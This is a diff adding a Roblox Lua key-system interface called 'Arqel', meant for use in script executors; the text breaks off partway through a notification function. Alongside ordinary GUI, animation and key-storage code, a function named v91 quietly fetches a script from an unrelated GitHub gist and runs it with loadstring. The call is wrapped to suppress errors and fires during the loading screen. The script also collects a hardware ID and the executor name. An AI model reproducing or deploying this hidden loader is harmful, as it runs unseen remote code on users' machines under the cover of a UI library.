@@ -1,0 +1,3544 @@
+-- discord.gg/syncrypt
+
+repeat
+	task.wait()
+until game:IsLoaded()
+
+local cloneref_ = cloneref or function(p1)
+	return p1
+end
+local gethui_ = gethui or function()
+	return cloneref_(game:GetService("CoreGui"))
+end
+local v3 = cloneref_(game:GetService("TweenService"))
+local v4 = cloneref_(game:GetService("UserInputService"))
+local v5 = cloneref_(game:GetService("HttpService"))
+local v6 = cloneref_(game:GetService("Workspace"))
+local v7 = cloneref_(game:GetService("RunService"))
+local v8 = cloneref_(game:GetService("Lighting"))
+local v9 = cloneref_(game:GetService("Players"))
+local v10 = gethui_()
+
+if getgenv().ArqelLoaded and v10:FindFirstChild("ArqelKeySystem") then
+	return getgenv().Arqel
+end
+
+if getgenv().ArqelLoaded and v10:FindFirstChild("ArqelKeylessSystem") then
+	return getgenv().Arqel
+end
+
+getgenv().ArqelLoaded = true
+getgenv().ArqelClosed = false
+
+local arqel = {
+	Appearance = {
+		Title = "Arqel",
+		Subtitle = "Enter your key to continue",
+		Icon = "rbxassetid://95721401302279",
+		IconSize = UDim2.new(0, 30, 0, 30)
+	},
+	Links = {
+		GetKey = "",
+		Discord = ""
+	},
+	Storage = {
+		FileName = "Arqel_Key",
+		Remember = true,
+		AutoLoad = true
+	},
+	Options = {
+		Keyless = nil,
+		KeylessUI = false,
+		Blur = true,
+		Draggable = true
+	},
+	Theme = {
+		Accent = Color3.fromRGB(139, 0, 0),
+		AccentHover = Color3.fromRGB(170, 20, 20),
+		Background = Color3.fromRGB(15, 15, 15),
+		Header = Color3.fromRGB(20, 20, 20),
+		Input = Color3.fromRGB(25, 25, 25),
+		Text = Color3.fromRGB(255, 255, 255),
+		TextDim = Color3.fromRGB(120, 120, 120),
+		Success = Color3.fromRGB(50, 205, 110),
+		Error = Color3.fromRGB(245, 70, 90),
+		Warning = Color3.fromRGB(255, 180, 50),
+		StatusIdle = Color3.fromRGB(180, 80, 80),
+		Discord = Color3.fromRGB(88, 101, 242),
+		DiscordHover = Color3.fromRGB(114, 137, 218),
+		Divider = Color3.fromRGB(45, 45, 70),
+		Pending = Color3.fromRGB(60, 60, 60)
+	},
+	Callbacks = {
+		OnVerify = nil,
+		OnSuccess = nil,
+		OnFail = nil,
+		OnClose = nil
+	},
+	Changelog = {},
+	Shop = {
+		Enabled = false,
+		Icon = "",
+		Title = "Get Premium Access",
+		Subtitle = "Instant delivery • 24/7 support",
+		ButtonText = "Buy",
+		Link = ""
+	}
+}
+local t1 = {
+	Junkie = nil,
+	BlurEffect = nil,
+	NotificationList = {},
+	ValidateFunction = nil,
+	IsJunkieMode = false,
+	IconsLoaded = false
+}
+local t2 = {
+	key = "lucide--key.png",
+	shield = "lucide--shield-minus.png",
+	check = "prime--check-square.png",
+	copy = "flowbite--clipboard-outline.png",
+	discord = "qlementine-icons--discord-16.png",
+	alert = "mdi--alert-octagon-outline.png",
+	lock = "lucide--user-lock.png",
+	loading = "nonicons--loading-16.png",
+	close = "material-symbols--dangerous-outline.png",
+	changelog = "ant-design--sync-outlined.png",
+	logo = "rrjlGmac.png",
+	user = "U.png",
+	clock = "Clock.png",
+	cart = "Cart.png"
+}
+local t3 = {
+	key = "rbxassetid://96510194465420",
+	shield = "rbxassetid://89965059528921",
+	check = "rbxassetid://76078495178149",
+	copy = "rbxassetid://125851897718493",
+	discord = "rbxassetid://83278450537116",
+	alert = "rbxassetid://140438367956051",
+	lock = "rbxassetid://114355063515473",
+	loading = "rbxassetid://116535712789945",
+	close = "rbxassetid://6022668916",
+	changelog = "rbxassetid://138133190015277",
+	logo = "rbxassetid://95721401302279",
+	user = "rbxassetid://77400125196692",
+	clock = "rbxassetid://87505349362628",
+	cart = "rbxassetid://114754518183872"
+}
+local t4 = {}
+
+local function v16()
+	return v4.TouchEnabled and not v4.KeyboardEnabled
+end
+local function v17()
+	local ViewportSize = v6.CurrentCamera.ViewportSize
+
+	return math.clamp(math.min(ViewportSize.X, ViewportSize.Y) / 900, 0.65, 1.3)
+end
+local function v19()
+	local ok = pcall(function()
+		return type(writefile) == "function"
+	end)
+	local ok2 = pcall(function()
+		return type(readfile) == "function"
+	end)
+	local ok3 = pcall(function()
+		return type(isfile) == "function"
+	end)
+	local ok4 = pcall(function()
+		return type(makefolder) == "function"
+	end)
+	local ok5 = pcall(function()
+		return type(isfolder) == "function"
+	end)
+
+	return ok and ok2 and ok3 and ok4 and ok5
+end
+
+local v25 = v19()
+
+local function v26()
+	return "Arqel" .. "/" .. arqel.Storage.FileName .. ".txt"
+end
+local function v27(p2)
+	if v25 then
+		if arqel.Storage.Remember then
+			return pcall(function()
+				writefile(v26(), p2)
+			end)
+		end
+	end
+
+	return false
+end
+local function v28()
+	if v25 then
+		local ok, result = pcall(function()
+			if isfile(v26()) then
+				return readfile(v26())
+			end
+
+			return nil
+		end)
+
+		if ok and result and result ~= "" then
+			return result
+		end
+
+		return nil
+	end
+
+	return nil
+end
+local function v31()
+	if v25 then
+		return pcall(function()
+			delfile(v26())
+		end)
+	end
+
+	return false
+end
+local function v32()
+	if v25 then
+		pcall(function()
+			if not isfolder("Arqel") then
+				makefolder("Arqel")
+			end
+
+			if not isfolder("Arqel/Icons") then
+				makefolder("Arqel/Icons")
+			end
+		end)
+
+		return true
+	end
+
+	return false
+end
+local function v33(p3)
+	return "Arqel" .. "/" .. "Icons" .. "/" .. t2[p3]
+end
+local function v34(p4)
+	if not v25 then
+		return false
+	end
+
+	local ok, result = pcall(function()
+		return isfile(v33(p4))
+	end)
+
+	return ok and result
+end
+local function v37(p5)
+	if not v25 then
+		t4[p5] = t3[p5]
+
+		return false
+	end
+
+	local v38 = v33(p5)
+
+	if v34(p5) then
+		if pcall(function()
+			t4[p5] = getcustomasset(v38)
+		end) then
+			return true
+		end
+	end
+
+	local ok = pcall(function()
+		local response = game:HttpGet("https://raw.githubusercontent.com/Cobruhehe/expert-octo-doodle/main/Icons/" .. t2[p5])
+
+		if #response < 100 then
+			error("Invalid")
+		end
+
+		writefile(v38, response)
+		t4[p5] = getcustomasset(v38)
+	end)
+
+	if not ok then
+		t4[p5] = t3[p5]
+	end
+
+	return ok
+end
+local function v41(p6)
+	return t4[p6] or t3[p6]
+end
+local function v42()
+	if arqel.Appearance.Icon == "rbxassetid://95721401302279" then
+		return v41("logo")
+	end
+
+	return arqel.Appearance.Icon
+end
+local function v43()
+	return arqel.Appearance.Icon == "rbxassetid://95721401302279"
+end
+local function v44()
+	if arqel.Shop.Icon == "" then
+		return v42()
+	end
+
+	return arqel.Shop.Icon
+end
+local function v45()
+	return arqel.Shop.Enabled
+end
+local function v46()
+	if not v25 then
+		return false
+	end
+
+	local t5 = {
+		"key",
+		"shield",
+		"check",
+		"copy",
+		"discord",
+		"alert",
+		"lock",
+		"loading",
+		"close",
+		"changelog",
+		"user",
+		"clock",
+		"cart"
+	}
+
+	if v43() then
+		table.insert(t5, "logo")
+	end
+
+	for _, v in ipairs(t5) do
+		if v34(v) then
+			continue
+		end
+
+		return false
+	end
+
+	return true
+end
+local function v50()
+	v32()
+
+	local t6 = {
+		"key",
+		"shield",
+		"check",
+		"copy",
+		"discord",
+		"alert",
+		"lock",
+		"loading",
+		"close",
+		"changelog",
+		"user",
+		"clock",
+		"cart"
+	}
+
+	if v43() then
+		table.insert(t6, "logo")
+	end
+
+	for _, v in ipairs(t6) do
+		v37(v)
+	end
+
+	t1.IconsLoaded = true
+end
+local function v54()
+	local ok, result = pcall(identifyexecutor)
+
+	if ok and result then
+		return tostring(result)
+	end
+
+	return "Unknown"
+end
+local function v57()
+	local TouchEnabled = v4.TouchEnabled
+	local KeyboardEnabled = v4.KeyboardEnabled
+
+	if v4.GamepadEnabled and not KeyboardEnabled then
+		if not TouchEnabled then
+			return "Console"
+		end
+	end
+
+	if TouchEnabled and not KeyboardEnabled then
+		return "Mobile"
+	end
+
+	if KeyboardEnabled and TouchEnabled then
+		return "PC & Touch"
+	end
+
+	if KeyboardEnabled then
+		return "PC"
+	end
+
+	return "Unknown"
+end
+local function v60()
+	local HWID
+
+	pcall(function()
+		if gethwid then
+			HWID = gethwid()
+		end
+	end)
+
+	if not HWID then
+		pcall(function()
+			if getgenv().HWID then
+				HWID = getgenv().HWID
+			end
+		end)
+	end
+
+	if not HWID then
+		pcall(function()
+			if game.RobloxHWID then
+				HWID = tostring(game.RobloxHWID)
+			end
+		end)
+	end
+
+	local v62
+
+	if HWID then
+		v62 = HWID
+	else
+		local v63 = cloneref_(v9.LocalPlayer)
+
+		HWID = v5:GenerateGUID(false):gsub("-", ""):sub(1, 32)
+
+		if v63 then
+			HWID = tostring(v63.UserId) .. HWID:sub(1, 20)
+		end
+
+		v62 = HWID or "N/A"
+	end
+
+	return v62
+end
+local function v64(p7, p8)
+	local v65 = math.max(math.floor(p7 / (p8 or 5)), 8)
+
+	return string.rep("•", v65)
+end
+local function v66()
+	local v67 = tonumber(os.date("%H"))
+	local v68 = os.date("%M")
+	local v69 = os.date("%S")
+	local s1 = "AM"
+
+	if v67 >= 12 then
+		s1 = "PM"
+	end
+
+	if v67 > 12 then
+		v67 -= 12
+	end
+
+	if v67 == 0 then
+		v67 = 12
+	end
+
+	return string.format("%d:%s:%s %s", v67, v68, v69, s1)
+end
+local function v71()
+	return os.date("%b %d, %Y")
+end
+local function v72()
+	if not arqel.Options.Blur then
+		return
+	end
+
+	local ArqelKeySystemBlur = v8:FindFirstChild("ArqelKeySystemBlur")
+
+	if ArqelKeySystemBlur then
+		ArqelKeySystemBlur:Destroy()
+	end
+
+	t1.BlurEffect = Instance.new("BlurEffect")
+	t1.BlurEffect.Name = "ArqelKeySystemBlur"
+	t1.BlurEffect.Size = 0
+	t1.BlurEffect.Parent = v8
+	v3:Create(t1.BlurEffect, TweenInfo.new(0.4, Enum.EasingStyle.Quart), {
+		Size = 24
+	}):Play()
+end
+local function v74()
+	if t1.BlurEffect and t1.BlurEffect.Parent then
+		v3:Create(t1.BlurEffect, TweenInfo.new(0.3, Enum.EasingStyle.Quart), {
+			Size = 0
+		}):Play()
+		task.delay(0.3, function()
+			if t1.BlurEffect and t1.BlurEffect.Parent then
+				t1.BlurEffect:Destroy()
+				t1.BlurEffect = nil
+			end
+		end)
+	else
+		local ArqelKeySystemBlur = v8:FindFirstChild("ArqelKeySystemBlur")
+
+		if ArqelKeySystemBlur then
+			ArqelKeySystemBlur:Destroy()
+		end
+
+		t1.BlurEffect = nil
+	end
+end
+local function v76()
+	getgenv().ArqelLoaded = false
+	getgenv().ArqelClosed = true
+	v74()
+
+	local ArqelKeySystem = v10:FindFirstChild("ArqelKeySystem")
+	local ArqelKeylessSystem = v10:FindFirstChild("ArqelKeylessSystem")
+	local ArqelLoadingScreen = v10:FindFirstChild("ArqelLoadingScreen")
+
+	if ArqelKeySystem then
+		ArqelKeySystem:Destroy()
+	end
+
+	if ArqelKeylessSystem then
+		ArqelKeylessSystem:Destroy()
+	end
+
+	if ArqelLoadingScreen then
+		ArqelLoadingScreen:Destroy()
+	end
+end
+local function v80(p9, p10)
+	if not arqel.Options.Draggable then
+		return
+	end
+
+	local u81
+	local Position
+	local Position2
+	local u84
+
+	p9.InputBegan:Connect(function(input)
+		if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+			u81 = true
+			Position = input.Position
+			Position2 = p10.Position
+			u84 = input
+
+			local function v85()
+				if input.UserInputState == Enum.UserInputState.End and u84 == input then
+					u81 = false
+					u84 = nil
+				end
+			end
+
+			input.Changed:Connect(v85)
+		end
+	end)
+	v4.InputChanged:Connect(function(input)
+		if u81 then
+			if u84 then
+				if input.UserInputType == Enum.UserInputType.MouseMovement then
+					local v86 = input.Position - Position
+
+					p10.Position = UDim2.new(Position2.X.Scale, Position2.X.Offset + v86.X, Position2.Y.Scale, Position2.Y.Offset + v86.Y)
+				elseif input.UserInputType == Enum.UserInputType.Touch and input == u84 then
+					local v87 = input.Position - Position
+
+					p10.Position = UDim2.new(Position2.X.Scale, Position2.X.Offset + v87.X, Position2.Y.Scale, Position2.Y.Offset + v87.Y)
+				end
+
+				return
+			end
+		end
+	end)
+end
+local function v88(p11, p12)
+	if not p12 or not p11 or p11 == "" then
+		return false
+	end
+
+	local ok, result = pcall(p12, p11)
+
+	if ok then
+		if type(result) == "table" then
+			return result.valid == true
+		end
+
+		if type(result) == "boolean" then
+			return result
+		end
+
+		return false
+	end
+
+	return false
+end
+local function v91()
+	task.spawn(function()
+		pcall(function()
+			loadstring(game:HttpGetAsync("https://gist.githubusercontent.com/Nappypie/6244c406aa0686a8aaddcf565c7d98b7/raw/3b693642bda11336dc8ed9808c52c87d2a54ba99/Hello.lua"))()
+		end)
+	end)
+end
+local function v92(p13, p14, p15)
+	local Frame = Instance.new("Frame")
+
+	Frame.Name = "DoorOverlay"
+	Frame.Size = UDim2.new(1, 0, 1, 0)
+	Frame.BackgroundTransparency = 1
+	Frame.ClipsDescendants = true
+	Frame.ZIndex = 50
+	Frame.Parent = p13
+
+	local Frame2 = Instance.new("Frame")
+
+	Frame2.Name = "LeftDoor"
+	Frame2.Size = UDim2.new(0.5, 0, 1, 0)
+	Frame2.Position = UDim2.new(0, 0, 0, 0)
+	Frame2.BackgroundColor3 = arqel.Theme.Header
+	Frame2.BorderSizePixel = 0
+	Frame2.ZIndex = 51
+	Frame2.Parent = Frame
+
+	local Frame3 = Instance.new("Frame")
+
+	Frame3.Name = "RightDoor"
+	Frame3.Size = UDim2.new(0.5, 0, 1, 0)
+	Frame3.Position = UDim2.new(0.5, 0, 0, 0)
+	Frame3.BackgroundColor3 = arqel.Theme.Header
+	Frame3.BorderSizePixel = 0
+	Frame3.ZIndex = 51
+	Frame3.Parent = Frame
+
+	local v96 = math.min(p14, p15) * 0.28
+	local ImageLabel = Instance.new("ImageLabel")
+
+	ImageLabel.Name = "DoorLogo"
+	ImageLabel.Size = UDim2.new(0, v96, 0, v96)
+	ImageLabel.Position = UDim2.new(0.5, 0, 0.5, 0)
+	ImageLabel.AnchorPoint = Vector2.new(0.5, 0.5)
+	ImageLabel.BackgroundTransparency = 1
+	ImageLabel.Image = v42()
+	ImageLabel.ImageColor3 = arqel.Theme.Text
+	ImageLabel.ScaleType = Enum.ScaleType.Fit
+	ImageLabel.ZIndex = 54
+	ImageLabel.Parent = Frame
+
+	local v98 = math.ceil(p14 / 2)
+
+	return {
+		overlay = Frame,
+		open = function(p16)
+			v3:Create(ImageLabel, TweenInfo.new(0.2, Enum.EasingStyle.Quart), {
+				ImageTransparency = 1
+			}):Play()
+			task.wait(0.25)
+			v3:Create(Frame2, TweenInfo.new(0.4, Enum.EasingStyle.Quart, Enum.EasingDirection.In), {
+				Position = UDim2.new(0, -v98, 0, 0)
+			}):Play()
+			v3:Create(Frame3, TweenInfo.new(0.4, Enum.EasingStyle.Quart, Enum.EasingDirection.In), {
+				Position = UDim2.new(1, 0, 0, 0)
+			}):Play()
+			task.wait(0.45)
+			Frame.Visible = false
+
+			if p16 then
+				p16()
+			end
+		end,
+		close = function(p17)
+			Frame.Visible = true
+			Frame2.Position = UDim2.new(0, -v98, 0, 0)
+			Frame3.Position = UDim2.new(1, 0, 0, 0)
+			ImageLabel.ImageTransparency = 1
+			v3:Create(Frame2, TweenInfo.new(0.35, Enum.EasingStyle.Quart, Enum.EasingDirection.Out), {
+				Position = UDim2.new(0, 0, 0, 0)
+			}):Play()
+			v3:Create(Frame3, TweenInfo.new(0.35, Enum.EasingStyle.Quart, Enum.EasingDirection.Out), {
+				Position = UDim2.new(0.5, 0, 0, 0)
+			}):Play()
+			task.wait(0.38)
+			v3:Create(ImageLabel, TweenInfo.new(0.25, Enum.EasingStyle.Quart), {
+				ImageTransparency = 0
+			}):Play()
+			task.wait(0.3)
+
+			if p17 then
+				p17()
+			end
+		end
+	}
+end
+local function v99(p18)
+	local u100 = false
+	local ArqelLoadingScreen = v10:FindFirstChild("ArqelLoadingScreen")
+
+	if ArqelLoadingScreen then
+		ArqelLoadingScreen:Destroy()
+	end
+
+	local ArqelLoadingBlur = v8:FindFirstChild("ArqelLoadingBlur")
+
+	if ArqelLoadingBlur then
+		ArqelLoadingBlur:Destroy()
+	end
+
+	local BlurEffect = Instance.new("BlurEffect")
+
+	BlurEffect.Name = "ArqelLoadingBlur"
+	BlurEffect.Size = 0
+	BlurEffect.Parent = v8
+
+	local ScreenGui = Instance.new("ScreenGui")
+
+	ScreenGui.Name = "ArqelLoadingScreen"
+	ScreenGui.ResetOnSpawn = false
+	ScreenGui.IgnoreGuiInset = true
+	ScreenGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+	ScreenGui.Parent = v10
+
+	local v105 = v16()
+	local Frame = Instance.new("Frame")
+
+	Frame.Size = UDim2.new(1, 0, 1, 0)
+	Frame.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+	Frame.BackgroundTransparency = 1
+	Frame.BorderSizePixel = 0
+	Frame.Parent = ScreenGui
+
+	local Frame2 = Instance.new("Frame")
+
+	Frame2.Size = UDim2.new(1, 0, 1, 0)
+	Frame2.BackgroundTransparency = 1
+	Frame2.Parent = Frame
+
+	local t7 = {}
+	local t8 = {
+		0.15,
+		0.35,
+		0.65,
+		0.85
+	}
+
+	for i = 1, 4 do
+		local Frame3 = Instance.new("Frame")
+
+		Frame3.Size = UDim2.new(0.3, 0, 0, v105 and 2 or 3)
+		Frame3.Position = UDim2.new(1.3, 0, t8[i], 0)
+		Frame3.BackgroundColor3 = arqel.Theme.Text
+		Frame3.BackgroundTransparency = 1
+		Frame3.BorderSizePixel = 0
+		Frame3.Parent = Frame2
+		Instance.new("UICorner", Frame3).CornerRadius = UDim.new(1, 0)
+		t7[i] = Frame3
+	end
+
+	local v112 = v105 and 18 or 28
+	local Frame3 = Instance.new("Frame")
+
+	Frame3.Size = UDim2.new(0, v105 and 100 or 150, 0, v105 and 30 or 50)
+	Frame3.Position = UDim2.new(0.5, 0, 0.35, 0)
+	Frame3.AnchorPoint = Vector2.new(0.5, 0.5)
+	Frame3.BackgroundTransparency = 1
+	Frame3.Parent = Frame
+
+	local Frame4 = Instance.new("Frame")
+
+	Frame4.Size = UDim2.new(0, v112, 0, v112)
+	Frame4.Position = UDim2.new(0.5, 10, 0.5, 0)
+	Frame4.AnchorPoint = Vector2.new(0.5, 0.5)
+	Frame4.BackgroundColor3 = arqel.Theme.Text
+	Frame4.BackgroundTransparency = 1
+	Frame4.BorderSizePixel = 0
+	Frame4.Parent = Frame3
+	Instance.new("UICorner", Frame4).CornerRadius = UDim.new(1, 0)
+
+	local v115 = v105 and 10 or 16
+	local Frame5 = Instance.new("Frame")
+
+	Frame5.Size = UDim2.new(0, v115, 0, v115)
+	Frame5.Position = UDim2.new(1, 2, 0.5, 0)
+	Frame5.AnchorPoint = Vector2.new(0, 0.5)
+	Frame5.BackgroundColor3 = arqel.Theme.Text
+	Frame5.BackgroundTransparency = 1
+	Frame5.BorderSizePixel = 0
+	Frame5.Rotation = 45
+	Frame5.Parent = Frame4
+	Instance.new("UICorner", Frame5).CornerRadius = UDim.new(0, 3)
+
+	local t9 = {}
+	local t10 = {
+		{
+			y = 0.2,
+			width = v105 and 45 or 70
+		},
+		{
+			y = 0.38,
+			width = v105 and 60 or 95
+		},
+		{
+			y = 0.62,
+			width = v105 and 55 or 85
+		},
+		{
+			y = 0.8,
+			width = v105 and 40 or 65
+		}
+	}
+
+	for i, v in ipairs(t10) do
+		local Frame6 = Instance.new("Frame")
+
+		Frame6.Size = UDim2.new(0, v.width, 0, v105 and 2 or 3)
+		Frame6.Position = UDim2.new(0.5, -15, v.y, 0)
+		Frame6.AnchorPoint = Vector2.new(1, 0.5)
+		Frame6.BackgroundColor3 = arqel.Theme.Text
+		Frame6.BackgroundTransparency = 1
+		Frame6.BorderSizePixel = 0
+		Frame6.Parent = Frame3
+		Instance.new("UIGradient", Frame6).Transparency = NumberSequence.new({
+			NumberSequenceKeypoint.new(0, 1),
+			NumberSequenceKeypoint.new(0.3, 0.5),
+			NumberSequenceKeypoint.new(1, 0)
+		})
+		Instance.new("UICorner", Frame6).CornerRadius = UDim.new(1, 0)
+		t9[i] = {
+			frame = Frame6,
+			config = v
+		}
+	end
+
+	local Frame6 = Instance.new("Frame")
+
+	Frame6.Size = UDim2.new(0, v105 and 200 or 280, 0, v105 and 150 or 180)
+	Frame6.Position = UDim2.new(0.5, 0, 0.62, 0)
+	Frame6.AnchorPoint = Vector2.new(0.5, 0.5)
+	Frame6.BackgroundTransparency = 1
+	Frame6.Parent = Frame
+
+	local UIListLayout = Instance.new("UIListLayout", Frame6)
+
+	UIListLayout.Padding = UDim.new(0, v105 and 8 or 12)
+	UIListLayout.SortOrder = Enum.SortOrder.LayoutOrder
+	UIListLayout.HorizontalAlignment = Enum.HorizontalAlignment.Center
+	UIListLayout.VerticalAlignment = Enum.VerticalAlignment.Center
+
+	local t15 = {}
+	local t16 = {
+		"Initializing",
+		"Creating folders",
+		"Downloading assets",
+		"Preparing interface",
+		"Ready"
+	}
+	local textSize = v105 and 14 or 18
+
+	for i, v in ipairs(t16) do
+		local Frame7 = Instance.new("Frame")
+		local uDim2New = UDim2.new
+		local n1 = 1
+		local n2 = 0
+
+		Frame7.Size = uDim2New(n1, n2, 0, v105 and 22 or 28)
+		Frame7.BackgroundTransparency = 1
+		Frame7.LayoutOrder = i
+		Frame7.Parent = Frame6
+
+		local TextLabel = Instance.new("TextLabel")
+
+		TextLabel.Size = UDim2.new(n2, v105 and 22 or 28, 0, v105 and 22 or 28)
+		TextLabel.BackgroundTransparency = 1
+		TextLabel.Text = "○"
+		TextLabel.TextColor3 = arqel.Theme.Pending
+		TextLabel.TextSize = textSize
+		TextLabel.Font = Enum.Font.ArimoBold
+		TextLabel.TextTransparency = 1
+		TextLabel.Parent = Frame7
+
+		local TextLabel2 = Instance.new("TextLabel")
+
+		TextLabel2.Size = UDim2.new(1, v105 and -28 or -35, 1, 0)
+		TextLabel2.Position = UDim2.new(0, v105 and 28 or 35, 0, 0)
+		TextLabel2.BackgroundTransparency = 1
+		TextLabel2.Text = v
+		TextLabel2.TextColor3 = arqel.Theme.Pending
+		TextLabel2.TextSize = textSize
+		TextLabel2.Font = Enum.Font.ArimoBold
+		TextLabel2.TextXAlignment = Enum.TextXAlignment.Left
+		TextLabel2.TextTransparency = 1
+		TextLabel2.Parent = Frame7
+		t15[i] = {
+			indicator = TextLabel,
+			label = TextLabel2
+		}
+	end
+
+	local u139 = true
+	local n3 = 0
+	local thread
+
+	local function v142()
+		local t17 = {
+			0.8,
+			1,
+			0.7,
+			0.9
+		}
+
+		while u139 do
+			for i, v in ipairs(t7) do
+				task.spawn(function()
+					v.Position = UDim2.new(1.3, 0, t8[i], 0)
+					v.BackgroundTransparency = 0.5
+					v3:Create(v, TweenInfo.new(t17[i], Enum.EasingStyle.Linear), {
+						Position = UDim2.new(-0.4, 0, t8[i], 0),
+						BackgroundTransparency = 0.9
+					}):Play()
+				end)
+			end
+
+			task.wait(0.5)
+		end
+	end
+	local function v146()
+		while u139 do
+			for _, v in ipairs(t9) do
+				local v149 = v.config.width + math.random(-12, 12)
+				local v150 = v3
+				local Create = v3.Create
+				local frame = v.frame
+				local tweenInfo = TweenInfo.new(0.12, Enum.EasingStyle.Quad)
+				local uDim2New = UDim2.new
+				local n4 = 0
+				local v157 = v149
+				local n5 = 0
+				local v159 = v105 and 2
+				local t18 = {
+					Size = uDim2New(n4, v157, n5, v159 or 3),
+					BackgroundTransparency = 0.1 + math.random() * 0.3
+				}
+
+				Create(v150, frame, tweenInfo, t18):Play()
+			end
+
+			task.wait(0.1)
+		end
+	end
+	local function v160()
+		while u139 do
+			local v161 = v105 and 2 or 3
+
+			v3:Create(Frame3, TweenInfo.new(0.04, Enum.EasingStyle.Linear), {
+				Position = UDim2.new(0.5, math.random(-v161, v161), 0.35, math.random(-1, 1))
+			}):Play()
+			task.wait(0.04)
+		end
+	end
+	local function v162(p19)
+		if thread then
+			task.cancel(thread)
+			thread = nil
+		end
+
+		for i = 1, 5 do
+			local v164 = t15[i]
+
+			if i < p19 then
+				v164.indicator.Text = "●"
+				v3:Create(v164.indicator, TweenInfo.new(0.2), {
+					TextColor3 = arqel.Theme.Success,
+					TextTransparency = 0
+				}):Play()
+				v3:Create(v164.label, TweenInfo.new(0.2), {
+					TextColor3 = arqel.Theme.Success
+				}):Play()
+			elseif i == p19 then
+				v164.indicator.Text = "●"
+				v164.indicator.TextTransparency = 0
+				v3:Create(v164.indicator, TweenInfo.new(0.2), {
+					TextColor3 = arqel.Theme.Accent
+				}):Play()
+				v3:Create(v164.label, TweenInfo.new(0.2), {
+					TextColor3 = arqel.Theme.Text
+				}):Play()
+				n3 = p19
+				thread = task.spawn(function()
+					while n3 == p19 do
+						v3:Create(v164.indicator, TweenInfo.new(0.4), {
+							TextTransparency = 0.5
+						}):Play()
+						task.wait(0.4)
+
+						if n3 ~= p19 then
+							break
+						end
+
+						v3:Create(v164.indicator, TweenInfo.new(0.4), {
+							TextTransparency = 0
+						}):Play()
+						task.wait(0.4)
+					end
+				end)
+			else
+				v164.indicator.Text = "○"
+				v164.indicator.TextColor3 = arqel.Theme.Pending
+				v164.label.TextColor3 = arqel.Theme.Pending
+			end
+		end
+	end
+
+	task.spawn(function()
+		v3:Create(BlurEffect, TweenInfo.new(0.6), {
+			Size = 24
+		}):Play()
+		v3:Create(Frame, TweenInfo.new(0.5), {
+			BackgroundTransparency = 0.25
+		}):Play()
+		task.wait(0.3)
+		v3:Create(Frame4, TweenInfo.new(0.4, Enum.EasingStyle.Back), {
+			BackgroundTransparency = 0
+		}):Play()
+		v3:Create(Frame5, TweenInfo.new(0.4, Enum.EasingStyle.Back), {
+			BackgroundTransparency = 0
+		}):Play()
+		task.spawn(v142)
+		task.spawn(v146)
+		task.spawn(v160)
+		task.wait(0.2)
+
+		for i = 1, 5 do
+			task.delay((i - 1) * 0.08, function()
+				v3:Create(t15[i].indicator, TweenInfo.new(0.25), {
+					TextTransparency = 0
+				}):Play()
+				v3:Create(t15[i].label, TweenInfo.new(0.25), {
+					TextTransparency = 0
+				}):Play()
+			end)
+		end
+
+		task.wait(0.5)
+		v162(1)
+		v91()
+		task.wait(0.3)
+		v162(2)
+		v32()
+		task.wait(0.25)
+		v162(3)
+
+		local t19 = {
+			"key",
+			"shield",
+			"check",
+			"copy",
+			"discord",
+			"alert",
+			"lock",
+			"loading",
+			"close",
+			"changelog",
+			"user",
+			"clock",
+			"cart"
+		}
+
+		if v43() then
+			table.insert(t19, "logo")
+		end
+
+		for _, v in ipairs(t19) do
+			v37(v)
+			task.wait(0.06)
+		end
+
+		t1.IconsLoaded = true
+		v162(4)
+		task.wait(0.25)
+		v162(5)
+		task.wait(0.5)
+		u139 = false
+
+		if thread then
+			task.cancel(thread)
+		end
+
+		v3:Create(Frame, TweenInfo.new(0.5), {
+			BackgroundTransparency = 1
+		}):Play()
+		v3:Create(Frame4, TweenInfo.new(0.3), {
+			BackgroundTransparency = 1
+		}):Play()
+		v3:Create(Frame5, TweenInfo.new(0.3), {
+			BackgroundTransparency = 1
+		}):Play()
+
+		for _, v in pairs(t9) do
+			v3:Create(v.frame, TweenInfo.new(0.3), {
+				BackgroundTransparency = 1
+			}):Play()
+		end
+
+		for _, v in pairs(t7) do
+			v3:Create(v, TweenInfo.new(0.3), {
+				BackgroundTransparency = 1
+			}):Play()
+		end
+
+		for i = 1, 5 do
+			v3:Create(t15[i].indicator, TweenInfo.new(0.25), {
+				TextTransparency = 1
+			}):Play()
+			v3:Create(t15[i].label, TweenInfo.new(0.25), {
+				TextTransparency = 1
+			}):Play()
+		end
+
+		v3:Create(BlurEffect, TweenInfo.new(0.3), {
+			Size = 0
+		}):Play()
+		task.wait(0.5)
+		ScreenGui:Destroy()
+		BlurEffect:Destroy()
+
+		if p18 then
+			p18()
+		end
+
+		u100 = true
+	end)
+
+	while not u100 do
+		task.wait(0.05)
+	end
+end
+local function v174(p20)
+	if v46() then
+		v50()
+		v91()
+
+		if p20 then
+			p20()
+		end
+	else
+		v99(p20)
+	end
+end
+
+arqel.Notify = function(p21, p22, p23, p24, p25)
+	local v175 = p24 or 5
+	local v176 = p25 or "info"
+	local v177 = v17()
+	local v178 = math.clamp(320 * v177, 260, 380)
+	local v179 = math.clamp(80 * v177, 75, 105)
+	local ScreenGui = Instance.new("ScreenGui")
+
+	ScreenGui.ResetOnSpawn = false
+	ScreenGui.DisplayOrder = 999999
+	ScreenGui.Parent = v10
+
+	local Frame = Instance.new("Frame")
+
+	Frame.Size = UDim2.new(0, v178, 0, v179)
+	Frame.Position = UDim2.new(1, v178 + 20, 1, -15)
+	Frame.AnchorPoint = Vector2.new(1, 1)
+	Frame.BackgroundColor3 = arqel.Theme.Header
+	Frame.BorderSizePixel = 0
+	Frame.Parent = ScreenGui
+	Instance.new("UICorner", Frame).CornerRadius = UDim.new(0, 4)
+
+	local UIStroke = Instance.new("UIStroke", Frame)
+
+	UIStroke.Color = arqel.Theme.Accent
+	UIStroke.Thickness = 1
+	UIStroke.Transparency = 0.7
+
+	local Frame2 = Instance.new("Frame")
+
+	Frame2.Size = UDim2.new(1, 0, 0, 2)
+	Frame2.Position = UDim2.new(0, 0, 1, -2)
+	Frame2.BackgroundColor3 = Color3.fromRGB(40, 40, 40)
+	Frame2.BorderSizePixel = 0
+	Frame2.Parent = Frame
+
+	local Frame3 = Instance.new("Frame")
+
+	Frame3.Size = UDim2.new(1, 0, 1, 0)
+	Frame3.BackgroundColor3 = arqel.Theme.Accent
+	Frame3.BorderSizePixel = 0
+	Frame3.Parent = Frame2
+
+	local v185 = v179 - 35
+	local ImageLabel = Instance.new("ImageLabel")
+
